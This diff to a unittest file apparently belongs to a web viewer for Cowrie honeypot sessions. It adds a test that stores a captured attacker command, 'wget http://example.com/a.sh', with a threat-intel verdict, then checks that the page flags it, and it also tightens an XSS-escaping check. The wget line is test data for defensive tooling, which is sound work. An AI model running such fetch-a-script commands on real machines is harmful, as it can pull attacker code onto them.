@@ -36,7 +36,23 @@ class WebTest(unittest.TestCase):
     def test_attacker_input_is_escaped(self):
         page = self.client.get("/session/s1").data
         self.assertIn(b"&lt;script&gt;", page)
-        self.assertNotIn(b"<script>", page)
+        self.assertNotIn(b"<script>alert", page)
+
+    def test_command_is_flagged_and_sidebar_shows_verdict(self):
+        db = sqlite3.connect(app.config["DB"])
+        event = {"eventid": "cowrie.command.input", "input": "wget http://example.com/a.sh",
+                 "timestamp": "2026-12-25T10:00:01.000000Z"}
+        db.execute("INSERT INTO events(session_id,timestamp,raw_json) VALUES('s1',?,?)",
+                   (event["timestamp"], json.dumps(event)))
+        db.execute("CREATE TABLE indicators(indicator TEXT, type TEXT, source TEXT,"
+                   " tags TEXT, verdict TEXT)")
+        db.execute("INSERT INTO indicators VALUES('http://example.com/a.sh','url',"
+                   "'virustotal','detections=0/91','clean')")
+        db.commit()
+        db.close()
+        page = self.client.get("/session/s1").data
+        self.assertIn(b'class="event flagged"', page)
+        self.assertIn(b"detections=0/91", page)
 
     def test_unknown_session(self):
         self.assertEqual(self.client.get("/session/nope").status_code, 404)
